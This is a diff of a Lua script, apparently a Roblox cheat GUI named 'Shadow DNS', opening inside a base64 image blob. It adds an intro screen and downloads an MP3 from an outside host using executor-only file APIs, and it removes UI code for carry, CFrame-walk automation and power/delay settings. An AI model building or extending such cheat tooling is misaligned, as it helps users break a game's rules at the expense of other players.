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]==]
+	local abc = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"
+	local map = {}
+	for i = 1, #abc do map[string.byte(abc, i)] = i - 1 end
+	local out, acc, bits = {}, 0, 0
+	for i = 1, #data do
+		local v = map[string.byte(data, i)]
+		if v then
+			acc = acc * 64 + v
+			bits = bits + 6
+			if bits >= 8 then
+				bits = bits - 8
+				local div = 2 ^ bits
+				out[#out + 1] = string.char(math.floor(acc / div) % 256)
+				acc = acc % div
+			end
+		end
+	end
+	pcall(writefile, INTRO_IMAGE_FILE, table.concat(out))
+	local ok, asset = pcall(getter, INTRO_IMAGE_FILE)
+	if ok and asset then return asset end
+	return nil
+end
+
+local INTRO_MUSIC_URL = "https://files.catbox.moe/y4q5y3.mp3"
+local INTRO_MUSIC_FILE = "cleanhub_intro_song_14.mp3"
+local INTRO_MUSIC_VOLUME = 1
+
+local function resolveIntroMusicId()
+	local assetGetter = getcustomasset or getsynasset
+	if type(assetGetter) == "function" and type(writefile) == "function" then
+		local exists = false
+		if type(isfile) == "function" then
+			pcall(function() exists = isfile(INTRO_MUSIC_FILE) end)
+		end
+		if not exists then
+			local ok, data = pcall(function() return game:HttpGet(INTRO_MUSIC_URL) end)
+			if ok and type(data) == "string" and #data > 0 then
+				pcall(writefile, INTRO_MUSIC_FILE, data)
+			end
+		end
+		local ok, asset = pcall(assetGetter, INTRO_MUSIC_FILE)
+		if ok and asset then return asset end
+	end
+	return INTRO_MUSIC_URL
+end
+
+local function playIntro()
+	local introGui = mk("ScreenGui", {
+		Name = "ShadowDuelsIntro",
+		ResetOnSpawn = false,
+		DisplayOrder = 2147483646,
+		IgnoreGuiInset = true,
+		Parent = host(),
+	})
+
+	local loadingOverlay = mk("Frame", {
+		Name = "ShadowDuelsIntro",
+		Size = UDim2.fromScale(1, 1),
+		BackgroundColor3 = Color3.fromRGB(0, 0, 0),
+		BorderSizePixel = 0,
+		ZIndex = 5000,
+		Parent = introGui,
+	})
+
+	local loadingArt = mk("ImageLabel", {
+		Size = UDim2.fromScale(1, 1),
+		BackgroundColor3 = Color3.fromRGB(10, 0, 0),
+		BackgroundTransparency = 0,
+		BorderSizePixel = 0,
+		ScaleType = Enum.ScaleType.Crop,
+		ZIndex = 5001,
+		Parent = loadingOverlay,
+	})
+	task.spawn(function()
+		local asset = getIntroImageAsset()
+		if asset and loadingArt.Parent then
+			loadingArt.Image = asset
+		end
+	end)
+	pcall(function() addMovingBlueLines(loadingOverlay, 8) end)
+
+	local shade = mk("Frame", {
+		Size = UDim2.fromScale(1, 1),
+		BackgroundColor3 = Color3.fromRGB(0, 0, 0),
+		BackgroundTransparency = 0.35,
+		BorderSizePixel = 0,
+		ZIndex = 5002,
+		Parent = loadingOverlay,
+	})
+
+	local loadingTitle = mk("TextLabel", {
+		BackgroundTransparency = 1,
+		AnchorPoint = Vector2.new(0.5, 0.5),
+		Position = UDim2.fromScale(0.5, 0.74),
+		Size = UDim2.new(0.9, 0, 0, 56),
+		Font = Enum.Font.GothamBlack,
+		Text = "SHADOW DNS",
+		TextColor3 = Color3.fromRGB(255, 255, 255),
+		TextScaled = true,
+		TextStrokeTransparency = 0.2,
+		ZIndex = 5003,
+		Parent = loadingOverlay,
+	})
+
+	local loadingStatus = mk("TextLabel", {
+		BackgroundTransparency = 1,
+		AnchorPoint = Vector2.new(0.5, 0.5),
+		Position = UDim2.fromScale(0.5, 0.83),
+		Size = UDim2.new(0.8, 0, 0, 22),
+		Font = Enum.Font.GothamMedium,
+		Text = "LOADING...",
+		TextColor3 = Color3.fromRGB(230, 230, 230),
+		TextSize = 14,
+		ZIndex = 5003,
+		Parent = loadingOverlay,
+	})
+
+	local loadingTrack = mk("Frame", {
+		AnchorPoint = Vector2.new(0.5, 0.5),
+		Position = UDim2.fromScale(0.5, 0.89),
+		Size = UDim2.new(0.4, 0, 0, 5),
+		BackgroundColor3 = Color3.fromRGB(80, 80, 80),
+		BorderSizePixel = 0,
+		ZIndex = 5003,
+		Parent = loadingOverlay,
+	})
+	round(loadingTrack, 99)
+
+	local loadingFill = mk("Frame", {
+		Size = UDim2.fromScale(0, 1),
+		BackgroundColor3 = Color3.fromRGB(255, 40, 50),
+		BorderSizePixel = 0,
+		ZIndex = 5004,
+		Parent = loadingTrack,
+	})
+	round(loadingFill, 99)
 	pcall(function()
-		local getAsset = getcustomasset or getsynasset
-		if type(writefile) == "function" and type(getAsset) == "function" then
-			writefile("resselmy_dns_bg.jpg", b64decode(BG_B64))
-			cardBg.Image = getAsset("resselmy_dns_bg.jpg")
-			cardBg.ImageTransparency = 0.25
-			cardBg.ImageColor3 = Color3.fromRGB(150, 118, 118) -- dimmed + slightly red so the text stays readable
-		end
+		TweenService:Create(loadingFill, TweenInfo.new(3.8, Enum.EasingStyle.Linear), {
+			Size = UDim2.fromScale(1, 1)
+		}):Play()
 	end)
-	BG_B64 = nil
-end
 
--- header
-local header = make("Frame", { Name = "Header", Size = UDim2.new(1, 0, 0, HEADER_H), BackgroundTransparency = 1, ZIndex = 2, Parent = card })
+	local skipLoading = mk("TextButton", {
+		AnchorPoint = Vector2.new(1, 0),
+		Position = UDim2.new(1, -18, 0, 16),
+		Size = UDim2.fromOffset(84, 32),
+		BackgroundColor3 = Color3.fromRGB(12, 12, 14),
+		BackgroundTransparency = 0.1,
+		BorderSizePixel = 0,
+		Font = Enum.Font.GothamBold,
+		Text = "SKIP  >",
+		TextColor3 = Color3.fromRGB(255, 255, 255),
+		TextSize = 12,
+		ZIndex = 5005,
+		AutoButtonColor = false,
+		Parent = loadingOverlay,
+	})
+	round(skipLoading, 8)
+	mk("UIStroke", { Color = Color3.fromRGB(220, 220, 220), Transparency = 0.3, Thickness = 1.2, Parent = skipLoading })
 
-local function chipLabel(btn, text)
-	return make("TextLabel", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Text = text, TextColor3 = L.textDim, TextSize = 11, TextXAlignment = Enum.TextXAlignment.Center, TextYAlignment = Enum.TextYAlignment.Center, ZIndex = 6, Parent = btn, _font = FONT.bold })
-end
-local function headerChip(xOffset, w, label)
-	local b = make("TextButton", { AnchorPoint = Vector2.new(1, 0.5), Position = UDim2.new(1, xOffset, 0, 34), Size = UDim2.new(0, w, 0, 30), BackgroundColor3 = L.ctrl, Text = "", ZIndex = 4, Parent = header })
-	surface(b, R_CTRL, L.ctrlHi, L.ctrl, L.hair, 0.4)
-	if label and label ~= "" then chipLabel(b, label) end
-	pressFeedback(b, scaleOf(b), { hover = 1.06 })
-	return b
-end
-local minBtn = make("TextButton", { AnchorPoint = Vector2.new(0.5, 0.5), Position = UDim2.new(0, 176, 0, 35), Size = UDim2.new(0, 180, 0, 60), BackgroundTransparency = 1, Text = "", ZIndex = 4, Parent = header })
-make("ImageLabel", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Image = MINI.logo, ScaleType = Enum.ScaleType.Fit, Visible = (MINI.logo ~= ""), Active = false, ZIndex = 5, Parent = minBtn })
-make("TextLabel", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Text = "DNS", TextColor3 = L.text, TextSize = 24, Visible = (MINI.logo == ""), ZIndex = 5, Parent = minBtn, _font = FONT.display })
-local streamBtn = make("TextButton", { AnchorPoint = Vector2.new(0, 0.5), Position = UDim2.new(0, PADDING, 0, 34), Size = UDim2.new(0, 62, 0, 30), BackgroundColor3 = L.ctrl, Text = "", ZIndex = 4, Parent = header })
-surface(streamBtn, R_CTRL, L.ctrlHi, L.ctrl, L.hair, 0.4)
-local streamLabel = chipLabel(streamBtn, "MASK")
-pressFeedback(streamBtn, scaleOf(streamBtn), { hover = 1.06 })
-local streamBtnSt = streamBtn:FindFirstChildWhichIsA("UIStroke")
-
--- body
-local body = make("Frame", { Name = "Body", Position = UDim2.new(0, 0, 0, HEADER_H), Size = UDim2.new(1, 0, 1, -HEADER_H), BackgroundTransparency = 1, ZIndex = 2, Parent = card })
-make("UIPadding", { PaddingTop = UDim.new(0, 2), PaddingBottom = UDim.new(0, PADDING), PaddingLeft = UDim.new(0, PADDING), PaddingRight = UDim.new(0, PADDING), Parent = body })
-local bodyLayout = make("UIListLayout", { FillDirection = Enum.FillDirection.Vertical, SortOrder = Enum.SortOrder.LayoutOrder, Padding = UDim.new(0, GAP), Parent = body })
-
-local function sectionLabel(text, order)
-	return make("TextLabel", { Size = UDim2.new(1, 0, 0, SEC_H), BackgroundTransparency = 1, Text = text, TextColor3 = L.accent, TextSize = 11, TextXAlignment = Enum.TextXAlignment.Left, LayoutOrder = order, ZIndex = 3, Parent = body, _font = FONT.heavy })
-end
-
-----------------------------------------------------------------------
--- 9 · components
-----------------------------------------------------------------------
-
-local function fieldWell(parent, props)
-	local w = make("Frame", { BackgroundColor3 = L.field, ZIndex = (props.z or 4), Parent = parent, Size = props.size, Position = props.pos })
-	corner(w, R_FIELD)
-	local st = stroke(w, L.fieldStroke, 0, 1)
-	local box = make("TextBox", { Position = UDim2.new(0, 10, 0, 0), Size = UDim2.new(1, -(16 + (props.unitW or 0)), 1, 0), BackgroundTransparency = 1, Text = "", PlaceholderText = props.placeholder or "", TextColor3 = L.text, PlaceholderColor3 = L.textMuted, TextSize = props.textSize or 14, TextXAlignment = Enum.TextXAlignment.Left, TextYAlignment = Enum.TextYAlignment.Center, ClearTextOnFocus = false, ZIndex = (props.z or 4) + 2, Parent = w, _font = props.mono and FONT.numBold or FONT.bold })
-	if props.unit then
-		make("TextLabel", { AnchorPoint = Vector2.new(1, 0), Position = UDim2.new(1, -10, 0, 0), Size = UDim2.new(0, props.unitW or 14, 1, 0), BackgroundTransparency = 1, Text = props.unit, TextColor3 = L.textMuted, TextSize = 11, TextXAlignment = Enum.TextXAlignment.Right, TextYAlignment = Enum.TextYAlignment.Center, ZIndex = (props.z or 4) + 2, Parent = w, _font = FONT.bold })
-	end
-	box.Focused:Connect(function() strokeTo(st, L.accent, 0, "snappy") end)
-	box.FocusLost:Connect(function() strokeTo(st, L.fieldStroke, 0, "snappy") end)
-	return { frame = w, box = box, stroke = st }
-end
-
--- flat switch row: label left, 36x20 switch right. returns { set = fn(on, animate) }
-local function switchRow(parent, yOffset, labelText, initial, onClick)
-	local row = make("Frame", { Position = UDim2.new(0, 0, 0, yOffset), Size = UDim2.new(1, 0, 0, 34), BackgroundTransparency = 1, ZIndex = 4, Parent = parent })
-	local hit = make("TextButton", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Text = "", ZIndex = 4, Parent = row })
-	local lbl = make("TextLabel", { Position = UDim2.new(0, 2, 0, 0), Size = UDim2.new(1, -(SW_W + 12), 1, 0), BackgroundTransparency = 1, Text = labelText, TextColor3 = L.text, TextSize = 13, TextXAlignment = Enum.TextXAlignment.Left, TextYAlignment = Enum.TextYAlignment.Center, TextTruncate = Enum.TextTruncate.AtEnd, ZIndex = 5, Parent = row, _font = FONT.med })
-	local sw = make("TextButton", { AnchorPoint = Vector2.new(1, 0.5), Position = UDim2.new(1, -2, 0.5, 0), Size = UDim2.fromOffset(SW_W, SW_H), BackgroundColor3 = L.track, Text = "", ZIndex = 5, Parent = row })
-	corner(sw, R_FULL)
-	local knob = make("Frame", { Name = "Knob", AnchorPoint = Vector2.new(0, 0.5), Position = UDim2.new(0, 2, 0.5, 0), Size = UDim2.fromOffset(KNOB_D, KNOB_D), BackgroundColor3 = L.knobOff, Active = false, ZIndex = 6, Parent = sw })
-	corner(knob, R_FULL)
-	local swScale = scaleOf(sw)
-	local state = initial == true
-	local function render(animate)
-		local swGoal = { BackgroundColor3 = state and L.accent or L.track }
-		local knobGoal = { Position = state and UDim2.new(1, -(KNOB_D + 2), 0.5, 0) or UDim2.new(0, 2, 0.5, 0), BackgroundColor3 = state and L.knobOn or L.knobOff }
-		lbl.TextColor3 = state and L.text or L.textDim
-		if animate then spring(sw, "snappy", swGoal) spring(knob, "bouncy", knobGoal)
-		else cancelSpring(sw) cancelSpring(knob) sw.BackgroundColor3 = swGoal.BackgroundColor3 knob.Position = knobGoal.Position knob.BackgroundColor3 = knobGoal.BackgroundColor3 end
-	end
-	local ready = false
-	local function set(on, animate) state = on == true render(ready and animate ~= false) ready = true end
-	set(state, false)
-	local function flip() set(not state, true) if onClick then onClick(state) end end
-	sw.MouseButton1Click:Connect(flip)
-	hit.MouseButton1Click:Connect(flip)
-	pressFeedback(sw, swScale, { hover = 1.06, press = 0.9, release = "bouncy" })
-	return { set = set, row = row }
-end
-
-local function stepPill(parent, kind, layoutOrder)
-	local b = make("TextButton", { Size = UDim2.new(1/4, -6, 1, 0), BackgroundColor3 = L.ctrl, Text = "", LayoutOrder = layoutOrder, ZIndex = 4, Parent = parent })
-	surface(b, R_FIELD, L.ctrlHi, L.ctrl, L.hair, 0.4)
-	mark(make("Frame", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, ZIndex = 6, Parent = b }), kind, 20, L.text, 6)
-	pressFeedback(b, scaleOf(b), { hover = 1.05 })
-	return b
-end
-
-local function button(parent, text, size, pos, layoutOrder, primary)
-	local b = make("TextButton", { Size = size, Position = pos, LayoutOrder = layoutOrder, BackgroundColor3 = primary and L.accent or L.ctrl, Text = "", ZIndex = 4, Parent = parent })
-	corner(b, R_FIELD)
-	if primary then grad(b, L.accent, L.accentDeep, 90) stroke(b, L.hair, 1, 1)
-	else surface(b, R_FIELD, L.ctrlHi, L.ctrl, L.hair, 0.4) end
-	make("TextLabel", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Text = text, TextColor3 = primary and L.knobOn or L.text, TextSize = 13, TextXAlignment = Enum.TextXAlignment.Center, TextYAlignment = Enum.TextYAlignment.Center, ZIndex = 6, Parent = b, _font = FONT.bold })
-	pressFeedback(b, scaleOf(b), { hover = 1.02, press = 0.97 })
-	return b
-end
-
-----------------------------------------------------------------------
--- 10 · ACTIVATE KEYBIND  (orders 3,4)
-----------------------------------------------------------------------
-
-sectionLabel("ACTIVATE KEYBIND", 3)
-local keyRow = make("TextButton", { Size = UDim2.new(1, 0, 0, ROW_H), BackgroundColor3 = L.field, Text = "", LayoutOrder = 4, ZIndex = 3, Parent = body })
-corner(keyRow, R_FIELD)
-local keyRowSt = stroke(keyRow, L.fieldStroke, 0, 1)
-pressFeedback(keyRow, scaleOf(keyRow), { hover = 1.01, press = 0.985 })
-local keyVal = make("TextLabel", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Text = "RightShift", TextColor3 = L.text, TextSize = 14, TextXAlignment = Enum.TextXAlignment.Center, TextYAlignment = Enum.TextYAlignment.Center, ZIndex = 4, Parent = keyRow, _font = FONT.num })
-
-----------------------------------------------------------------------
--- 11 · UI SCALE  (orders 5,6)
-----------------------------------------------------------------------
-
-sectionLabel("UI SCALE", 5)
-local scaleRow = make("Frame", { Size = UDim2.new(1, 0, 0, ROW_H), BackgroundTransparency = 1, LayoutOrder = 6, ZIndex = 3, Parent = body })
-make("UIListLayout", { FillDirection = Enum.FillDirection.Horizontal, SortOrder = Enum.SortOrder.LayoutOrder, Padding = UDim.new(0, 8), Parent = scaleRow })
-local scaleMinus = stepPill(scaleRow, "minus", 1)
-local scaleValFrame = make("Frame", { Size = UDim2.new(1/2, -6, 1, 0), BackgroundColor3 = L.field, LayoutOrder = 2, ZIndex = 4, Parent = scaleRow })
-corner(scaleValFrame, R_FIELD)
-stroke(scaleValFrame, L.fieldStroke, 0, 1)
-local scaleValLbl = make("TextLabel", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Text = "100%", TextColor3 = L.text, TextSize = 14, TextXAlignment = Enum.TextXAlignment.Center, TextYAlignment = Enum.TextYAlignment.Center, ZIndex = 5, Parent = scaleValFrame, _font = FONT.num })
-local scalePlus = stepPill(scaleRow, "plus", 3)
-
-----------------------------------------------------------------------
--- 12 · AUTO SWITCH ON CARRY  (orders 7,8)
-----------------------------------------------------------------------
-
-local autoSectionLabel = sectionLabel("AUTO SWITCH ON CARRY", 7)
-local autoContainer = make("Frame", { Size = UDim2.new(1, 0, 0, ROW_H), BackgroundTransparency = 1, LayoutOrder = 8, ZIndex = 3, Parent = body })
-local autoRowBox = make("Frame", { Size = UDim2.new(1, 0, 0, ROW_H), BackgroundColor3 = L.bg, BackgroundTransparency = 0.15, ZIndex = 3, Parent = autoContainer })
-surface(autoRowBox, R_FIELD, L.bg2, L.bg, L.hair, 0.5)
-make("UIPadding", { PaddingLeft = UDim.new(0, 10), PaddingRight = UDim.new(0, 10), Parent = autoRowBox })
-local autoToggle   -- forward (switch)
-local carryRow = make("Frame", { Position = UDim2.new(0, 0, 0, 44), Size = UDim2.new(1, 0, 0, ROW_H), BackgroundTransparency = 1, Visible = false, ZIndex = 3, Parent = autoContainer })
-local carryDelayPill = fieldWell(carryRow, { size = UDim2.new(0.5, -4, 1, 0), pos = UDim2.new(0, 0, 0, 0), placeholder = "carry delay", unit = "S", unitW = 14, textSize = 13, mono = true })
-local carryPowerPill = fieldWell(carryRow, { size = UDim2.new(0.5, -4, 1, 0), pos = UDim2.new(0.5, 4, 0, 0), placeholder = "carry size", unit = "M", unitW = 14, textSize = 13, mono = true })
-local carryBox, carryPowerBox = carryDelayPill.box, carryPowerPill.box
-
-----------------------------------------------------------------------
--- 13 · AUTOMATION  (orders 9,10) — CFrame walk only
-----------------------------------------------------------------------
-
-sectionLabel("AUTOMATION", 9)
-local autoMationBox = make("Frame", { Size = UDim2.new(1, 0, 0, 68), BackgroundColor3 = L.bg, BackgroundTransparency = 0.15, LayoutOrder = 10, ZIndex = 3, Parent = body })
-surface(autoMationBox, R_FIELD, L.bg2, L.bg, L.hair, 0.5)
-make("UIPadding", { PaddingLeft = UDim.new(0, 10), PaddingRight = UDim.new(0, 10), Parent = autoMationBox })
-local walkToggle   -- forward
-
-----------------------------------------------------------------------
--- 14 · POWER / DELAY  (orders 11,12) — moved here, before ACTIVATE
-----------------------------------------------------------------------
-
-sectionLabel("POWER  /  DELAY", 11)
-local verContainer = make("Frame", { Size = UDim2.new(1, 0, 0, ROW_H), BackgroundTransparency = 1, LayoutOrder = 12, ZIndex = 3, Parent = body })
-local powerPill = fieldWell(verContainer, { size = UDim2.new(0.5, -4, 1, 0), pos = UDim2.new(0, 0, 0, 0), placeholder = "power", unit = "M", unitW = 14, mono = true })
-local delayPill = fieldWell(verContainer, { size = UDim2.new(0.5, -4, 1, 0), pos = UDim2.new(0.5, 4, 0, 0), placeholder = "delay", unit = "S", unitW = 14, mono = true })
-local powerBox, customBox = powerPill.box, delayPill.box
-local miniLogo, miniLogoLabel  -- forward
-
-local function parseDelay(s, fallback)
-	local v = tonumber(s)
-	if not v then return fallback, false end
-	return math.clamp(v, DELAY_MIN, DELAY_MAX), true
-end
-local function parsePowerM(s, fallback)
-	local m = tonumber((tostring(s):gsub("%s*[Mm]$", "")))
-	if not m or m <= 0 then return fallback, false end
-	return math.clamp(math.floor(m * 1000000 + 0.5), POWER_MIN, POWER_MAX), true
-end
-local function updateVersionUI() if miniLogoLabel then miniLogoLabel.Text = Engine.carry and "C" or "DNS" end end
-local function applyActive()
-	if Engine.carry then Engine.delay, Engine.power = Engine.carryDelay, Engine.carryPower
-	else Engine.delay, Engine.power = Engine.custom, Engine.customPower end
-	updateVersionUI()
-end
-
-----------------------------------------------------------------------
--- 15 · ACTIVATE (the one signature button)  (order 20)
-----------------------------------------------------------------------
-
-local actGroup = make("Frame", { Size = UDim2.new(1, 0, 0, TOGGLE_H), BackgroundTransparency = 1, LayoutOrder = 20, ZIndex = 3, Parent = body })
-local actGlow = make("Frame", { AnchorPoint = Vector2.new(0.5, 0.5), Position = UDim2.new(0.5, 0, 0.5, 0), Size = UDim2.fromScale(1, 1), BackgroundColor3 = L.good, BackgroundTransparency = 1, ZIndex = 3, Parent = actGroup })
-corner(actGlow, R_CTRL)
-local toggle = make("TextButton", { Size = UDim2.new(1, 0, 1, 0), BackgroundColor3 = L.ctrl, Text = "", ZIndex = 4, Parent = actGroup })
-corner(toggle, R_CTRL)
-local toggleGrad = grad(toggle, L.ctrlHi, L.ctrl, 90)
-local toggleSt = stroke(toggle, L.hair, 0.35, 1.2)
-local toggleLabel = make("TextLabel", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Text = "ACTIVATE", TextColor3 = L.text, TextSize = 16, TextXAlignment = Enum.TextXAlignment.Center, TextYAlignment = Enum.TextYAlignment.Center, ZIndex = 5, Parent = toggle, _font = FONT.heavy })
-pressFeedback(toggle, scaleOf(toggle), { hover = 1.02, press = 0.97 })
-
-----------------------------------------------------------------------
--- 16 · mini bar
-----------------------------------------------------------------------
-
-local miniBar = make("Frame", { Name = "MiniBar", Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Visible = false, ZIndex = 2, Parent = card })
--- closed GUI: RESSELMY DNS logo (click it to open the full GUI) + big ACTIVATE button
-do
-	miniLogo = make("TextButton", { AnchorPoint = Vector2.new(0.5, 0), Position = UDim2.new(0.5, 0, 0, 6), Size = UDim2.new(0, 150, 0, 50), BackgroundTransparency = 1, Text = "", ZIndex = 4, Parent = miniBar })
-	make("ImageLabel", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Image = MINI.logo, ScaleType = Enum.ScaleType.Fit, Visible = (MINI.logo ~= ""), Active = false, ZIndex = 5, Parent = miniLogo })
-	miniLogoLabel = make("TextLabel", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Text = "DNS", TextColor3 = L.white, TextSize = 30, Visible = (MINI.logo == ""), ZIndex = 5, Parent = miniLogo, _font = FONT.display })
-end
-do -- L chip: lock / unlock (locked = window can't be dragged and the logo won't open the menu)
-	local lockBtn = make("TextButton", { AnchorPoint = Vector2.new(0.5, 0.5), Position = UDim2.new(0, 252, 0, 31), Size = UDim2.new(0, 30, 0, 30), BackgroundColor3 = MINI.dark, BackgroundTransparency = 0.2, Text = "", ZIndex = 4, Parent = miniBar })
-	corner(lockBtn, 10)
-	local lockSt = stroke(lockBtn, MINI.edge, 0, 1.5)
-	local lockLbl = make("TextLabel", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Text = "L", TextColor3 = L.white, TextSize = 16, TextXAlignment = Enum.TextXAlignment.Center, TextYAlignment = Enum.TextYAlignment.Center, ZIndex = 5, Parent = lockBtn, _font = FONT.heavy })
-	local lockSc = scaleOf(lockBtn)
-	pressFeedback(lockBtn, lockSc, { hover = 1.08 })
-	lockBtn.MouseButton1Click:Connect(function()
-		MINI.locked = not MINI.locked
-		spring(lockBtn, "snappy", { BackgroundColor3 = MINI.locked and L.accent or MINI.dark })
-		lockBtn.BackgroundTransparency = MINI.locked and 0 or 0.2
-		lockLbl.Text = MINI.locked and "L" or "L"
-		lockLbl.TextColor3 = MINI.locked and L.white or L.textDim
-		strokeTo(lockSt, MINI.locked and L.accent or MINI.edge, 0, "snappy")
-		toast("info", "L", MINI.locked and "Locked" or "Unlocked", { key = "lock" })
-	end)
-	lockLbl.TextColor3 = L.textDim
-end
-local miniBtn = make("TextButton", { Position = UDim2.new(0, 16, 0, 64), Size = UDim2.new(0, 268, 0, 80), BackgroundColor3 = MINI.dark, BackgroundTransparency = 0.2, Text = "", ZIndex = 3, Parent = miniBar })
-corner(miniBtn, 16)
